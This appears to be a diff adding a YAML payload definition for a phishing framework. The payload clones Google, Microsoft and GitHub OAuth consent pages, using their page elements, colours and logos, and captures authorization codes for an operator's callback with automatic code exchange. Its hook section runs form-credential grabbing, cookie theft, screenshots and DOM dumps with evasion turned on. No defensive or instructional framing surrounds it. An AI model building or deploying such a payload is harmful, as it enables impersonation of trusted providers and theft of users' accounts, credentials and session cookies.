@@ -1,0 +1,69 @@
+name: OAuth Consent Phish
+description: Fake OAuth consent pages for major providers to capture authorization codes
+type: phishing
+version: "1.0"
+
+payload:
+  delivery: oauth_consent
+  auto_execute: false
+
+  providers:
+    - name: google
+      consent_url: "https://accounts.google.com/o/oauth2/v2/auth"
+      clone_elements:
+        - ".consent-card"
+        - "#submit_approve_access"
+        - ".app-info"
+      scopes_display:
+        - "Read your email"
+        - "Manage your contacts"
+        - "View your calendar"
+      brand_color: "#4285f4"
+      logo: google_logo
+
+    - name: microsoft
+      consent_url: "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
+      clone_elements:
+        - ".ext-sign-in-box"
+        - "#idBtn_Accept"
+        - ".app-name"
+      scopes_display:
+        - "Read your profile"
+        - "Read your mail"
+        - "Access your files"
+      brand_color: "#0078d4"
+      logo: microsoft_logo
+
+    - name: github
+      consent_url: "https://github.com/login/oauth/authorize"
+      clone_elements:
+        - ".oauth-permissions"
+        - "#js-oauth-authorize-btn"
+        - ".application-main"
+      scopes_display:
+        - "Access your repositories"
+        - "Read your profile"
+        - "Manage your gists"
+      brand_color: "#24292e"
+      logo: github_logo
+
+  capture:
+    authorization_code: true
+    state_parameter: true
+    redirect_uri: "{operator_domain}/callback"
+    code_exchange: auto
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+
+  delayed_modules:
+    - delay: 30
+      module: spy/screenshot
+    - delay: 60
+      module: recon/dom_dump
+
+  persistence: false
+  evasion: true
